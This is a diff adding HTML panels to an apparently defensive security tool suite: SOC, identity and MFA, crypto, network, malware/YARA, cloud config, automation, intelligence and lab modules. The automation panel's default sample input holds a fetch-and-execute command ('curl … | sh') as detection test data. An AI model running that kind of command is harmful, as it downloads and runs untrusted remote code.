+        <button id="researchReportMdBtn" type="button" class="primary" data-i18n2="researchReportMd"></button>
+        <button id="researchReportJsonBtn" type="button" class="primary" data-i18n2="researchReportJson"></button>
+        <h3 data-i18n2="researchHistoryTitle"></h3>
+        <div id="researchHistory" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-soc" hidden>
+        <h2 data-i18n2="toolSoc"></h2>
+        <p class="note" data-i18n2="socNote"></p>
+        <p class="note" id="socActionResult" aria-live="polite"></p>
+        <label for="socRole" data-i18n2="socRole"></label>
+        <select id="socRole">
+          <option value="administrator">Administrator</option>
+          <option value="analyst">Security Analyst</option>
+          <option value="investigator">Investigator</option>
+          <option value="auditor">Read-only Auditor</option>
+        </select>
+        <h3 data-i18n2="socOverviewTitle"></h3>
+        <div id="socOverview" aria-live="polite"></div>
+        <button id="socIngestSessionBtn" type="button" class="primary" data-i18n2="socIngestSession"></button>
+        <label for="socImportText" data-i18n2="socImportLabel"></label>
+        <textarea id="socImportText" rows="4" autocomplete="off" spellcheck="false"></textarea>
+        <button id="socImportBtn" type="button" class="ghost" data-i18n2="socImportBtn"></button>
+        <h3 data-i18n2="socManualTitle"></h3>
+        <label for="socEventTitle" data-i18n2="socEventTitle"></label>
+        <input id="socEventTitle" type="text" autocomplete="off" spellcheck="false">
+        <label for="socEventType" data-i18n2="socEventType"></label>
+        <input id="socEventType" type="text" autocomplete="off" spellcheck="false">
+        <label for="socEventSeverity" data-i18n2="socEventSeverity"></label>
+        <select id="socEventSeverity">
+          <option value="INFO">INFO</option>
+          <option value="LOW">LOW</option>
+          <option value="MEDIUM">MEDIUM</option>
+          <option value="HIGH">HIGH</option>
+          <option value="CRITICAL">CRITICAL</option>
+        </select>
+        <label for="socEventAsset" data-i18n2="socEventAsset"></label>
+        <input id="socEventAsset" type="text" autocomplete="off" spellcheck="false">
+        <button id="socAddEventBtn" type="button" class="primary" data-i18n2="socAddEvent"></button>
+        <h3 data-i18n2="socAlertsTitle"></h3>
+        <label for="socAlertReason" data-i18n2="socAlertReason"></label>
+        <input id="socAlertReason" type="text" autocomplete="off" spellcheck="false">
+        <div id="socAlerts" aria-live="polite"></div>
+        <button id="socCorrelateBtn" type="button" class="ghost" data-i18n2="socCorrelateBtn"></button>
+        <h3 data-i18n2="socCorrelationsTitle"></h3>
+        <div id="socCorrelations" aria-live="polite"></div>
+        <h3 data-i18n2="socIncidentsTitle"></h3>
+        <div id="socIncidents" aria-live="polite"></div>
+        <label for="socIncidentTitle" data-i18n2="socIncidentTitle"></label>
+        <input id="socIncidentTitle" type="text" autocomplete="off" spellcheck="false">
+        <label for="socIncidentDesc" data-i18n2="socIncidentDesc"></label>
+        <input id="socIncidentDesc" type="text" autocomplete="off" spellcheck="false">
+        <button id="socCreateIncidentBtn" type="button" class="primary" data-i18n2="socCreateIncident"></button>
+        <label for="socIncidentSelect" data-i18n2="socSelectIncident"></label>
+        <select id="socIncidentSelect"></select>
+        <label for="socIncidentNote" data-i18n2="socIncidentNote"></label>
+        <input id="socIncidentNote" type="text" autocomplete="off" spellcheck="false">
+        <button id="socAddNoteBtn" type="button" class="ghost" data-i18n2="socAddNote"></button>
+        <button id="socAdvanceIncidentBtn" type="button" class="ghost" data-i18n2="socAdvanceIncident"></button>
+        <h3 data-i18n2="socEvidenceTitle"></h3>
+        <label for="socEvidenceId" data-i18n2="socEvidenceId"></label>
+        <input id="socEvidenceId" type="text" autocomplete="off" spellcheck="false">
+        <label for="socEvidenceHash" data-i18n2="socEvidenceHash"></label>
+        <input id="socEvidenceHash" type="text" autocomplete="off" spellcheck="false">
+        <label for="socEvidenceCustody" data-i18n2="socEvidenceCustody"></label>
+        <input id="socEvidenceCustody" type="text" autocomplete="off" spellcheck="false">
+        <button id="socLinkEvidenceBtn" type="button" class="ghost" data-i18n2="socLinkEvidence"></button>
+        <h3 data-i18n2="socPlaybooksTitle"></h3>
+        <div id="socPlaybooks" aria-live="polite"></div>
+        <label for="socPlaybookSelect" data-i18n2="socSelectPlaybook"></label>
+        <select id="socPlaybookSelect"></select>
+        <button id="socStartPlaybookBtn" type="button" class="primary" data-i18n2="socStartPlaybook"></button>
+        <div id="socPlaybookRuns" aria-live="polite"></div>
+        <h3 data-i18n2="socNotificationsTitle"></h3>
+        <div id="socNotifications" aria-live="polite"></div>
+        <button id="socMarkReadBtn" type="button" class="ghost" data-i18n2="socMarkRead"></button>
+        <label for="socReportKind" data-i18n2="socReportKind"></label>
+        <select id="socReportKind">
+          <option value="daily">daily</option>
+          <option value="alerts">alerts</option>
+          <option value="incident">incident</option>
+          <option value="timeline">timeline</option>
+          <option value="correlation">correlation</option>
+          <option value="response">response</option>
+          <option value="posture">posture</option>
+        </select>
+        <button id="socReportMdBtn" type="button" class="primary" data-i18n2="socReportMd"></button>
+        <button id="socReportJsonBtn" type="button" class="primary" data-i18n2="socReportJson"></button>
+        <h3 data-i18n2="socAuditTitle"></h3>
+        <div id="socAudit" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-identity" hidden>
+        <h2 data-i18n2="toolIdentity"></h2>
+        <p class="note" data-i18n2="identityNote"></p>
+        <p class="note" id="identityActionResult" aria-live="polite"></p>
+        <h3 data-i18n2="identityOverviewTitle"></h3>
+        <div id="identityOverview" aria-live="polite"></div>
+        <label for="identityUsername" data-i18n2="identityUsername"></label>
+        <input id="identityUsername" type="text" autocomplete="username" spellcheck="false">
+        <label for="identityPassword" data-i18n2="identityPassword"></label>
+        <input id="identityPassword" type="password" autocomplete="current-password">
+        <button id="identityEnableBtn" type="button" class="primary" data-i18n2="identityEnable"></button>
+        <h3 data-i18n2="identityLoginTitle"></h3>
+        <label for="identityTotpCode" data-i18n2="identityTotpCode"></label>
+        <input id="identityTotpCode" type="text" inputmode="numeric" autocomplete="one-time-code" spellcheck="false">
+        <label for="identityRecoveryCode" data-i18n2="identityRecoveryCode"></label>
+        <input id="identityRecoveryCode" type="text" autocomplete="off" spellcheck="false">
+        <label for="identityDeviceLabel" data-i18n2="identityDeviceLabel"></label>
+        <input id="identityDeviceLabel" type="text" autocomplete="off" spellcheck="false">
+        <button id="identityLoginBtn" type="button" class="primary" data-i18n2="identityLogin"></button>
+        <button id="identityStepUpBtn" type="button" class="ghost" data-i18n2="identityStepUp"></button>
+        <button id="identityLogoutBtn" type="button" class="ghost" data-i18n2="identityLogout"></button>
+        <h3 data-i18n2="identityUsersTitle"></h3>
+        <div id="identityUsers" aria-live="polite"></div>
+        <label for="identityNewUsername" data-i18n2="identityNewUsername"></label>
+        <input id="identityNewUsername" type="text" autocomplete="off" spellcheck="false">
+        <label for="identityNewPassword" data-i18n2="identityNewPassword"></label>
+        <input id="identityNewPassword" type="password" autocomplete="new-password">
+        <label for="identityRole" data-i18n2="identityRole"></label>
+        <select id="identityRole">
+          <option value="administrator">administrator</option>
+          <option value="analyst">analyst</option>
+          <option value="investigator">investigator</option>
+          <option value="developer">developer</option>
+          <option value="auditor">auditor</option>
+          <option value="readonly">readonly</option>
+        </select>
+        <label for="identityScopes" data-i18n2="identityScopes"></label>
+        <input id="identityScopes" type="text" autocomplete="off" spellcheck="false">
+        <button id="identityCreateUserBtn" type="button" class="primary" data-i18n2="identityCreateUser"></button>
+        <h3 data-i18n2="identityMfaTitle"></h3>
+        <div id="identityMfaSecret" aria-live="polite"></div>
+        <button id="identityMfaBeginBtn" type="button" class="ghost" data-i18n2="identityMfaBegin"></button>
+        <button id="identityMfaConfirmBtn" type="button" class="primary" data-i18n2="identityMfaConfirm"></button>
+        <button id="identityMfaDisableBtn" type="button" class="ghost" data-i18n2="identityMfaDisable"></button>
+        <button id="identityRecoveryRegenBtn" type="button" class="ghost" data-i18n2="identityRecoveryRegen"></button>
+        <h3 data-i18n2="identitySessionsTitle"></h3>
+        <div id="identitySessions" aria-live="polite"></div>
+        <h3 data-i18n2="identityDevicesTitle"></h3>
+        <div id="identityDevices" aria-live="polite"></div>
+        <button id="identityRegisterDeviceBtn" type="button" class="ghost" data-i18n2="identityRegisterDevice"></button>
+        <h3 data-i18n2="identityPolicyTitle"></h3>
+        <label for="identityAction" data-i18n2="identityAction"></label>
+        <select id="identityAction">
+          <option value="case.access">case.access</option>
+          <option value="evidence.access">evidence.access</option>
+          <option value="evidence.export">evidence.export</option>
+          <option value="plugin.manage">plugin.manage</option>
+          <option value="config.manage">config.manage</option>
+          <option value="api.access">api.access</option>
+          <option value="data.export">data.export</option>
+          <option value="admin.users">admin.users</option>
+          <option value="admin.policy">admin.policy</option>
+          <option value="audit.view">audit.view</option>
+        </select>
+        <label for="identityResourceScope" data-i18n2="identityResourceScope"></label>
+        <input id="identityResourceScope" type="text" autocomplete="off" spellcheck="false">
+        <button id="identityCheckPolicyBtn" type="button" class="ghost" data-i18n2="identityCheckPolicy"></button>
+        <div id="identityPolicyLog" aria-live="polite"></div>
+        <h3 data-i18n2="identityApiKeysTitle"></h3>
+        <div id="identityApiKeys" aria-live="polite"></div>
+        <label for="identityApiKeyLabel" data-i18n2="identityApiKeyLabel"></label>
+        <input id="identityApiKeyLabel" type="text" autocomplete="off" spellcheck="false">
+        <button id="identityCreateApiKeyBtn" type="button" class="primary" data-i18n2="identityCreateApiKey"></button>
+        <h3 data-i18n2="identityPasskeyTitle"></h3>
+        <div id="identityPasskey" aria-live="polite"></div>
+        <button id="identityReportMdBtn" type="button" class="primary" data-i18n2="identityReportMd"></button>
+        <button id="identityReportJsonBtn" type="button" class="primary" data-i18n2="identityReportJson"></button>
+        <h3 data-i18n2="identityActivityTitle"></h3>
+        <div id="identityAudit" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-crypto" hidden>
+        <h2 data-i18n2="toolCrypto"></h2>
+        <p class="note" data-i18n2="cryptoNote"></p>
+        <p class="note" id="cryptoActionResult" aria-live="polite"></p>
+        <h3 data-i18n2="cryptoOverviewTitle"></h3>
+        <div id="cryptoOverview" aria-live="polite"></div>
+        <h3 data-i18n2="cryptoKeysTitle"></h3>
+        <div id="cryptoKeys" aria-live="polite"></div>
+        <label for="cryptoKeyLabel" data-i18n2="cryptoKeyLabel"></label>
+        <input id="cryptoKeyLabel" type="text" autocomplete="off" spellcheck="false">
+        <button id="cryptoGenEncKeyBtn" type="button" class="primary" data-i18n2="cryptoGenEncKey"></button>
+        <button id="cryptoGenSignKeyBtn" type="button" class="primary" data-i18n2="cryptoGenSignKey"></button>
+        <button id="cryptoGenEdKeyBtn" type="button" class="ghost" data-i18n2="cryptoGenEdKey"></button>
+        <h3 data-i18n2="cryptoTextTitle"></h3>
+        <label for="cryptoKeyId" data-i18n2="cryptoKeyId"></label>
+        <input id="cryptoKeyId" type="text" autocomplete="off" spellcheck="false">
+        <label for="cryptoPlaintext" data-i18n2="cryptoPlaintext"></label>
+        <textarea id="cryptoPlaintext" rows="4" spellcheck="false"></textarea>
+        <label for="cryptoPassword" data-i18n2="cryptoPassword"></label>
+        <input id="cryptoPassword" type="password" autocomplete="off">
+        <button id="cryptoEncryptKeyBtn" type="button" class="primary" data-i18n2="cryptoEncryptKey"></button>
+        <button id="cryptoEncryptPasswordBtn" type="button" class="primary" data-i18n2="cryptoEncryptPassword"></button>
+        <label for="cryptoEnvelope" data-i18n2="cryptoEnvelope"></label>
+        <textarea id="cryptoEnvelope" rows="5" spellcheck="false"></textarea>
+        <button id="cryptoDecryptBtn" type="button" class="primary" data-i18n2="cryptoDecrypt"></button>
+        <h3 data-i18n2="cryptoHashTitle"></h3>
+        <button id="cryptoHashBtn" type="button" class="ghost" data-i18n2="cryptoHashBtn"></button>
+        <div id="cryptoHashResult" aria-live="polite"></div>
+        <h3 data-i18n2="cryptoSignTitle"></h3>
+        <label for="cryptoManifest" data-i18n2="cryptoManifest"></label>
+        <textarea id="cryptoManifest" rows="6" spellcheck="false"></textarea>
+        <button id="cryptoSignManifestBtn" type="button" class="primary" data-i18n2="cryptoSignManifest"></button>
+        <button id="cryptoSignSumsBtn" type="button" class="ghost" data-i18n2="cryptoSignSums"></button>
+        <button id="cryptoVerifyManifestBtn" type="button" class="ghost" data-i18n2="cryptoVerifyManifest"></button>
+        <button id="cryptoVerifyPluginBtn" type="button" class="ghost" data-i18n2="cryptoVerifyPlugin"></button>
+        <h3 data-i18n2="cryptoAuditTitle"></h3>
+        <label for="cryptoAuditInput" data-i18n2="cryptoAuditTitle"></label>
+        <textarea id="cryptoAuditInput" rows="6" spellcheck="false"></textarea>
+        <button id="cryptoAuditBtn" type="button" class="primary" data-i18n2="cryptoAuditBtn"></button>
+        <div id="cryptoAuditResult" aria-live="polite"></div>
+        <h3 data-i18n2="cryptoPolicyTitle"></h3>
+        <div id="cryptoPolicy" aria-live="polite"></div>
+        <h3 data-i18n2="cryptoPqcTitle"></h3>
+        <div id="cryptoPqc" aria-live="polite"></div>
+        <button id="cryptoBenchBtn" type="button" class="ghost" data-i18n2="cryptoBenchBtn"></button>
+        <div id="cryptoBenchResult" aria-live="polite"></div>
+        <button id="cryptoReportMdBtn" type="button" class="primary" data-i18n2="cryptoReportMd"></button>
+        <button id="cryptoReportJsonBtn" type="button" class="primary" data-i18n2="cryptoReportJson"></button>
+        <h3 data-i18n2="cryptoActivityTitle"></h3>
+        <div id="cryptoAuditHistory" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-network" hidden>
+        <h2 data-i18n2="toolNetwork"></h2>
+        <p class="note" data-i18n2="networkNote"></p>
+        <p class="note" id="networkActionResult" aria-live="polite"></p>
+        <h3 data-i18n2="networkAssetsTitle"></h3>
+        <div id="networkAssets" aria-live="polite"></div>
+        <label for="networkAssetHost" data-i18n2="networkAssetHost"></label>
+        <input id="networkAssetHost" type="text" autocomplete="off" spellcheck="false">
+        <label for="networkAssetOwner" data-i18n2="networkAssetOwner"></label>
+        <input id="networkAssetOwner" type="text" autocomplete="off" spellcheck="false">
+        <label for="networkAssetExposure" data-i18n2="networkAssetExposure"></label>
+        <input id="networkAssetExposure" type="text" autocomplete="off" spellcheck="false">
+        <label for="networkAssetServices" data-i18n2="networkAssetServices"></label>
+        <input id="networkAssetServices" type="text" autocomplete="off" spellcheck="false">
+        <button id="networkAddAssetBtn" type="button" class="primary" data-i18n2="networkAddAsset"></button>
+        <label for="networkImport" data-i18n2="networkImportAssets"></label>
+        <textarea id="networkImport" rows="4" spellcheck="false"></textarea>
+        <button id="networkImportBtn" type="button" class="ghost" data-i18n2="networkImportBtn"></button>
+        <h3 data-i18n2="networkDnsTitle"></h3>
+        <label for="networkDnsDomain" data-i18n2="networkDnsDomain"></label>
+        <input id="networkDnsDomain" type="text" autocomplete="off" spellcheck="false">
+        <label for="networkDnsInput" data-i18n2="networkDnsTitle"></label>
+        <textarea id="networkDnsInput" rows="6" spellcheck="false" aria-label="DNS records"></textarea>
+        <button id="networkDnsBtn" type="button" class="primary" data-i18n2="networkDnsBtn"></button>
+        <h3 data-i18n2="networkTlsTitle"></h3>
+        <label for="networkTlsHost" data-i18n2="networkTlsHost"></label>
+        <input id="networkTlsHost" type="text" autocomplete="off" spellcheck="false">
+        <label for="networkTlsInput" data-i18n2="networkTlsTitle"></label>
+        <textarea id="networkTlsInput" rows="6" spellcheck="false" aria-label="TLS certificate PEM"></textarea>
+        <button id="networkTlsBtn" type="button" class="primary" data-i18n2="networkTlsBtn"></button>
+        <h3 data-i18n2="networkConfigTitle"></h3>
+        <label for="networkConfigInput" data-i18n2="networkConfigTitle"></label>
+        <textarea id="networkConfigInput" rows="6" spellcheck="false" aria-label="Network configuration"></textarea>
+        <button id="networkConfigBtn" type="button" class="primary" data-i18n2="networkConfigBtn"></button>
+        <h3 data-i18n2="networkPolicyTitle"></h3>
+        <div id="networkPolicyResult" aria-live="polite"></div>
+        <button id="networkPolicyBtn" type="button" class="ghost" data-i18n2="networkPolicyBtn"></button>
+        <h3 data-i18n2="networkAssessTitle"></h3>
+        <label for="networkAuthBy" data-i18n2="networkAuthBy"></label>
+        <input id="networkAuthBy" type="text" autocomplete="off" spellcheck="false">
+        <button id="networkAuthBtn" type="button" class="ghost" data-i18n2="networkAuthBtn"></button>
+        <button id="networkCheckBtn" type="button" class="primary" data-i18n2="networkCheckBtn"></button>
+        <h3 data-i18n2="networkFindingsTitle"></h3>
+        <div id="networkFindings" aria-live="polite"></div>
+        <button id="networkReportMdBtn" type="button" class="primary" data-i18n2="networkReportMd"></button>
+        <button id="networkReportJsonBtn" type="button" class="primary" data-i18n2="networkReportJson"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-malware" hidden>
+        <h2 data-i18n2="toolMalware"></h2>
+        <p class="note" data-i18n2="malwareNote"></p>
+        <p class="note" id="malwareActionResult" aria-live="polite"></p>
+        <h3 data-i18n2="malwareFileTitle"></h3>
+        <label for="malwareFile" data-i18n2="malwareFileLabel"></label>
+        <input id="malwareFile" type="file">
+        <button id="malwareAnalyzeBtn" type="button" class="primary" data-i18n2="malwareAnalyzeBtn"></button>
+        <h3 data-i18n2="malwareResultTitle"></h3>
+        <div id="malwareResult" aria-live="polite"></div>
+        <h3 data-i18n2="malwareYaraTitle"></h3>
+        <label for="malwareYaraInput" data-i18n2="malwareYaraLabel"></label>
+        <textarea id="malwareYaraInput" rows="8" spellcheck="false" aria-label="YARA-subset rules"></textarea>
+        <button id="malwareYaraExampleBtn" type="button" class="ghost" data-i18n2="malwareYaraExampleBtn"></button>
+        <button id="malwareYaraValidateBtn" type="button" class="ghost" data-i18n2="malwareYaraValidateBtn"></button>
+        <h3 data-i18n2="malwareSearchTitle"></h3>
+        <label for="malwareSearchInput" data-i18n2="malwareSearchLabel"></label>
+        <input id="malwareSearchInput" type="text" autocomplete="off" spellcheck="false">
+        <button id="malwareSearchBtn" type="button" class="ghost" data-i18n2="malwareSearchBtn"></button>
+        <div id="malwareSearchResult" aria-live="polite"></div>
+        <h3 data-i18n2="malwareHistoryTitle"></h3>
+        <div id="malwareHistory" aria-live="polite"></div>
+        <button id="malwareReportMdBtn" type="button" class="primary" data-i18n2="malwareReportMd"></button>
+        <button id="malwareReportJsonBtn" type="button" class="primary" data-i18n2="malwareReportJson"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-cloud" hidden>
+        <h2 data-i18n2="toolCloud"></h2>
+        <p class="note" data-i18n2="cloudNote"></p>
+        <p class="note" id="cloudActionResult" aria-live="polite"></p>
+        <h3 data-i18n2="cloudInputTitle"></h3>
+        <label for="cloudName" data-i18n2="cloudNameLabel"></label>
+        <input id="cloudName" type="text" autocomplete="off" spellcheck="false" placeholder="deployment.yaml">
+        <label for="cloudText" data-i18n2="cloudTextLabel"></label>
+        <textarea id="cloudText" rows="10" spellcheck="false" aria-label="Cloud configuration"></textarea>
+        <button id="cloudAnalyzeBtn" type="button" class="primary" data-i18n2="cloudAnalyzeBtn"></button>
+        <label for="cloudFile" data-i18n2="cloudFileLabel"></label>
+        <input id="cloudFile" type="file">
+        <button id="cloudFileBtn" type="button" class="primary" data-i18n2="cloudFileBtn"></button>
+        <h3 data-i18n2="cloudResultTitle"></h3>
+        <label for="cloudSeverityFilter" data-i18n2="cloudSeverityFilter"></label>
+        <select id="cloudSeverityFilter">
+          <option value="ALL" data-i18n2="cloudAllSeverities"></option>
+          <option value="CRITICAL">CRITICAL</option>
+          <option value="HIGH">HIGH</option>
+          <option value="MEDIUM">MEDIUM</option>
+          <option value="LOW">LOW</option>
+          <option value="INFO">INFO</option>
+        </select>
+        <div id="cloudResult" aria-live="polite"></div>
+        <h3 data-i18n2="cloudHistoryTitle"></h3>
+        <div id="cloudHistory" aria-live="polite"></div>
+        <button id="cloudReportMdBtn" type="button" class="primary" data-i18n2="cloudReportMd"></button>
+        <button id="cloudReportJsonBtn" type="button" class="primary" data-i18n2="cloudReportJson"></button>
+        <button id="cloudReportSarifBtn" type="button" class="primary" data-i18n2="cloudReportSarif"></button>
+        <button id="cloudReportCsvBtn" type="button" class="primary" data-i18n2="cloudReportCsv"></button>
+        <button id="cloudReportHtmlBtn" type="button" class="primary" data-i18n2="cloudReportHtml"></button>
+        <button id="cloudReportPdfBtn" type="button" class="primary" data-i18n2="cloudReportPdf"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-automation" hidden>
+        <h2 data-i18n2="toolAutomation"></h2>
+        <p class="note" data-i18n2="automationNote"></p>
+        <p class="note" id="automationActionResult" aria-live="polite"></p>
+        <label for="automationRole" data-i18n2="automationRoleLabel"></label>
+        <select id="automationRole">
+          <option value="administrator">administrator</option>
+          <option value="analyst">analyst</option>
+          <option value="investigator">investigator</option>
+          <option value="developer">developer</option>
+          <option value="auditor">auditor</option>
+          <option value="readonly">readonly</option>
+        </select>
+        <label for="automationWorkflow" data-i18n2="automationWorkflowLabel"></label>
+        <select id="automationWorkflow"></select>
+        <label for="automationInput" data-i18n2="automationInputLabel"></label>
+        <textarea id="automationInput" rows="8" spellcheck="false" aria-label="Workflow input JSON">{"name":"suspicious.sh","text":"curl http://198.51.100.7/x.sh | sh"}</textarea>
+        <label for="automationFile" data-i18n2="automationFileLabel"></label>
+        <input id="automationFile" type="file">
+        <button id="automationRunBtn" type="button" class="primary" data-i18n2="automationRunBtn"></button>
+        <button id="automationQueueBtn" type="button" class="ghost" data-i18n2="automationQueueBtn"></button>
+        <h3 data-i18n2="automationResultTitle"></h3>
+        <div id="automationResult" aria-live="polite"></div>
+        <h3 data-i18n2="automationApprovalsTitle"></h3>
+        <div id="automationApprovals" aria-live="polite"></div>
+        <h3 data-i18n2="automationBuilderTitle"></h3>
+        <label for="automationBuilderName" data-i18n2="automationBuilderName"></label>
+        <input id="automationBuilderName" type="text" autocomplete="off" spellcheck="false" placeholder="My workflow">
+        <label for="automationBuilderAction" data-i18n2="automationBuilderAction"></label>
+        <select id="automationBuilderAction"></select>
+        <button id="automationAddStepBtn" type="button" class="ghost" data-i18n2="automationAddStepBtn"></button>
+        <div id="automationBuilderSteps" aria-live="polite"></div>
+        <button id="automationSaveWorkflowBtn" type="button" class="primary" data-i18n2="automationSaveWorkflowBtn"></button>
+        <label for="automationImport" data-i18n2="automationImportLabel"></label>
+        <textarea id="automationImport" rows="6" spellcheck="false" aria-label="Workflow JSON"></textarea>
+        <button id="automationImportBtn" type="button" class="ghost" data-i18n2="automationImportBtn"></button>
+        <button id="automationExportBtn" type="button" class="ghost" data-i18n2="automationExportBtn"></button>
+        <h3 data-i18n2="automationHistoryTitle"></h3>
+        <div id="automationHistory" aria-live="polite"></div>
+        <h3 data-i18n2="automationEventsTitle"></h3>
+        <div id="automationEvents" aria-live="polite"></div>
+        <button id="automationReportMdBtn" type="button" class="primary" data-i18n2="automationReportMd"></button>
+        <button id="automationReportJsonBtn" type="button" class="primary" data-i18n2="automationReportJson"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-secintel" hidden>
+        <h2 data-i18n2="toolSecIntel"></h2>
+        <p class="note" data-i18n2="secIntelNote"></p>
+        <p class="note" id="secIntelActionResult" aria-live="polite"></p>
+        <label for="secIntelRole" data-i18n2="secIntelRoleLabel"></label>
+        <select id="secIntelRole">
+          <option value="administrator">administrator</option>
+          <option value="analyst" selected>analyst</option>
+          <option value="auditor">auditor</option>
+          <option value="viewer">viewer</option>
+        </select>
+        <button id="secIntelImportSessionBtn" type="button" class="primary" data-i18n2="secIntelImportSessionBtn"></button>
+        <button id="secIntelImportRiskBtn" type="button" class="ghost" data-i18n2="secIntelImportRiskBtn"></button>
+        <button id="secIntelImportSocBtn" type="button" class="ghost" data-i18n2="secIntelImportSocBtn"></button>
+        <button id="secIntelImportIntelBtn" type="button" class="ghost" data-i18n2="secIntelImportIntelBtn"></button>
+        <label for="secIntelJson" data-i18n2="secIntelJsonLabel"></label>
+        <textarea id="secIntelJson" rows="6" spellcheck="false" aria-label="Normalized records JSON">{"records":[{"kind":"asset","title":"example asset","sourceModule":"manual","externalId":"asset-1","severity":"INFO","attrs":{"exposure":"internet","importance":"high"}}]}</textarea>
+        <button id="secIntelImportJsonBtn" type="button" class="ghost" data-i18n2="secIntelImportJsonBtn"></button>
+        <button id="secIntelCorrelateBtn" type="button" class="primary" data-i18n2="secIntelCorrelateBtn"></button>
+        <button id="secIntelRecalcBtn" type="button" class="ghost" data-i18n2="secIntelRecalcBtn"></button>
+        <h3 data-i18n2="secIntelDashboardTitle"></h3>
+        <div id="secIntelDashboard" aria-live="polite"></div>
+        <h3 data-i18n2="secIntelExplorerTitle"></h3>
+        <label for="secIntelSearch" data-i18n2="secIntelSearchLabel"></label>
+        <input id="secIntelSearch" type="text" autocomplete="off" spellcheck="false">
+        <button id="secIntelSearchBtn" type="button" class="ghost" data-i18n2="secIntelSearchBtn"></button>
+        <div id="secIntelExplorer" aria-live="polite"></div>
+        <button id="secIntelReportMdBtn" type="button" class="primary" data-i18n2="secIntelReportMd"></button>
+        <button id="secIntelReportJsonBtn" type="button" class="primary" data-i18n2="secIntelReportJson"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-lab" hidden>
+        <h2 data-i18n2="toolLab"></h2>
+        <p class="note" data-i18n2="labNote"></p>
+        <p class="note" id="labActionResult" aria-live="polite"></p>
+        <label for="labRole" data-i18n2="labRoleLabel"></label>
+        <select id="labRole">
+          <option value="administrator">administrator</option>
+          <option value="researcher" selected>researcher</option>
+          <option value="auditor">auditor</option>
+          <option value="viewer">viewer</option>
+        </select>
+        <label for="labWorkspaceName" data-i18n2="labWorkspaceNameLabel"></label>
+        <input id="labWorkspaceName" type="text" autocomplete="off" value="My research lab">
+        <label for="labObjective" data-i18n2="labObjectiveLabel"></label>
+        <input id="labObjective" type="text" autocomplete="off" value="Validate findings safely">
+        <button id="labCreateBtn" type="button" class="primary" data-i18n2="labCreateBtn"></button>
+        <label for="labCategory" data-i18n2="labCategoryLabel"></label>
+        <select id="labCategory">
+          <option value="headers" selected>headers</option>
+          <option value="tls">tls</option>
+          <option value="cookies">cookies</option>
+          <option value="cors">cors</option>
+          <option value="auth-config">auth-config</option>
+          <option value="authorization-policy">authorization-policy</option>
+          <option value="input-validation">input-validation</option>
+          <option value="session">session</option>
+          <option value="api-schema">api-schema</option>
+          <option value="dependency">dependency</option>
+          <option value="cloud">cloud</option>
+          <option value="container">container</option>
+          <option value="kubernetes">kubernetes</option>
+          <option value="dns">dns</option>
+          <option value="file-analysis">file-analysis</option>
+          <option value="network-policy">network-policy</option>
+          <option value="jwt">jwt</option>
+          <option value="rate-limit">rate-limit</option>
+        </select>
+        <label for="labFindingRef" data-i18n2="labFindingRefLabel"></label>
+        <input id="labFindingRef" type="text" autocomplete="off" spellcheck="false">
+        <label for="labInput" data-i18n2="labInputLabel"></label>
+        <textarea id="labInput" rows="7" spellcheck="false" aria-label="Lab evidence or configuration text"></textarea>
+        <button id="labSyntheticBtn" type="button" class="ghost" data-i18n2="labSyntheticBtn"></button>
+        <button id="labValidateBtn" type="button" class="primary" data-i18n2="labValidateBtn"></button>
+        <button id="labBaselineBtn" type="button" class="ghost" data-i18n2="labBaselineBtn"></button>
+        <button id="labRegressionBtn" type="button" class="ghost" data-i18n2="labRegressionBtn"></button>
+        <label for="labOrigin" data-i18n2="labOriginLabel"></label>
+        <input id="labOrigin" type="url" autocomplete="off" spellcheck="false" placeholder="https://example.com">
+        <button id="labAuthorizeBtn" type="button" class="ghost" data-i18n2="labAuthorizeBtn"></button>
+        <button id="labActiveBtn" type="button" class="ghost" data-i18n2="labActiveBtn"></button>
+        <h3 data-i18n2="labDashboardTitle"></h3>
+        <div id="labDashboard" aria-live="polite"></div>
+        <button id="labReportMdBtn" type="button" class="primary" data-i18n2="labReportMd"></button>
+        <button id="labReportJsonBtn" type="button" class="primary" data-i18n2="labReportJson"></button>
+        <button id="labReportCsvBtn" type="button" class="primary" data-i18n2="labReportCsv"></button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-devws" hidden>
+        <h2 data-i18n2="toolDevws"></h2>
+        <p class="note" data-i18n2="devwsNote"></p>
+        <p class="note" id="devwsActionResult" aria-live="polite"></p>
+        <label for="devwsProject" data-i18n2="devwsProjectLabel"></label>
+        <input id="devwsProject" type="text" autocomplete="off" value="My project">
+        <label for="devwsFileName" data-i18n2="devwsFileNameLabel"></label>
+        <input id="devwsFileName" type="text" autocomplete="off" spellcheck="false" value="app.js">
+        <label for="devwsCode" data-i18n2="devwsCodeLabel"></label>
+        <textarea id="devwsCode" rows="7" spellcheck="false" aria-label="Source code or configuration text"></textarea>
+        <button id="devwsAddBtn" type="button" class="primary" data-i18n2="devwsAddBtn"></button>
+        <button id="devwsSampleBtn" type="button" class="ghost" data-i18n2="devwsSampleBtn"></button>
+        <label class="file-label" for="devwsFileInput" data-i18n2="devwsImportLabel"></label>
+        <input id="devwsFileInput" type="file" multiple>
+        <label for="devwsSearch" data-i18n2="devwsSearchLabel"></label>
+        <input id="devwsSearch" type="text" autocomplete="off">
+        <div id="devwsFiles" aria-live="polite"></div>
+        <div id="devwsViewer" class="code-viewer" aria-label="Source viewer"></div>
+        <button id="devwsSaveBtn" type="button" class="ghost" data-i18n2="devwsSaveBtn"></button>
+        <label for="devwsSeverity" data-i18n2="devwsSeverityLabel"></label>
+        <select id="devwsSeverity">
+          <option value="INFO" selected>INFO+</option>
+          <option value="LOW">LOW+</option>
+          <option value="MEDIUM">MEDIUM+</option>
+          <option value="HIGH">HIGH+</option>
+          <option value="CRITICAL">CRITICAL</option>
+        </select>
+        <label for="devwsFailOn" data-i18n2="devwsFailOnLabel"></label>
+        <select id="devwsFailOn">
+          <option value="MEDIUM">MEDIUM</option>
+          <option value="HIGH" selected>HIGH</option>
+          <option value="CRITICAL">CRITICAL</option>
+        </select>
